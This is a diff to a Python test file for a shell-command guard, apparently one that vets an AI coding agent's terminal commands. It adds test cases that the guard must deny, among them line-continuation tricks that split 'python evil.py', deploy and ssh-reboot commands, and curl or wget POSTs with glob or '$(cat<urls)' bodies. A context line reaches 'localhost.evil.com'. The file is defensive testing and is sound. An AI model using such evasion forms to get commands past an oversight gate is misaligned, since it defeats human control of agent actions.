@@ -76,6 +76,7 @@ def _make_approved_workspace(path: Path, cmd: str) -> tuple[Path, str]:
     'curl -X POST http://localhost:3000/api -H "Accept: text/html, application/json" -d \'{"a":1,"b":2}\'',
     'curl -X POST http://localhost:3000/home -d x=1',
     'curl -X POST http://localhost:3000/api -H "X-Env: dev" -d x=1',
+    'curl -X POST http://localhost:3000/api?a=1 -d x=1',
     'curl -sS -f --json \'{"a":1}\' http://localhost:8000/items',
     'curl -sXPOST http://localhost/ping',
     'curl -X DELETE https://localhost:8443/v1/cache',
@@ -124,6 +125,10 @@ def test_sc04_sc05_benign_comments_and_claude_pytest_pass(tmp_path):
     'curl -X POST http://localhost:3000/ -H "it\'s" -d $(cat<urls)',
     'curl -X POST http://localhost:3000/ -H "a\'" -d $(cat<urls) -H "\'"',
     'wget --post-data=x http://localhost:3000/ --header "a\'" --header $(cat<urls)',
+    'curl -X POST http://localhost:3000/ -d *',
+    'curl -X POST http://localhost:3000/ -d ?',
+    'curl -X POST http://localhost:3000/ -d [a-z]*',
+    'wget --method POST --post-data * http://localhost:3000/',
     'iwr -Uri http://localhost.evil.com/api -Method POST -Body x',
     'iwr -Method POST -Body x localhost:5000/api',
 ))
@@ -199,9 +204,26 @@ def test_sc08_proxy_env_and_daemon_ports_denied(tmp_path, cmd):
     'echo {# ; python evil.py',
     'echo a # & python evil.py',
     'python -m pytest `python evil.py`',
+    'python \\\n-c "x"',
+    'py\\\nthon evil.py',
 ))
 def test_sc09a_sterilization_bypasses_all_denied(cmd):
     dec = hive_sterilization.check_terminal_sterilization(cmd)
+    assert dec is not None and dec['decision'] == 'deny', (cmd, dec)
+
+
+@pytest.mark.parametrize('cmd', (
+    'docker \\\ncompose up -d',
+    'docker compose \\\nup -d',
+    'npm \\\nrun deploy',
+    'systemctl \\\nrestart nginx',
+    's\\\nsh root@pve reboot',
+    'docker `\ncompose up -d',
+    'docker ^\r\ncompose up -d',
+))
+def test_pre_w2b4b_line_continuations_cannot_hide_deploys(tmp_path, cmd):
+    assert hive_shell_lex.classify_commands(cmd)['kind'] == 'DEPLOY', cmd
+    dec = hive_deploy_gate.deploy_command_decision(cmd, str(tmp_path))
     assert dec is not None and dec['decision'] == 'deny', (cmd, dec)
 
 
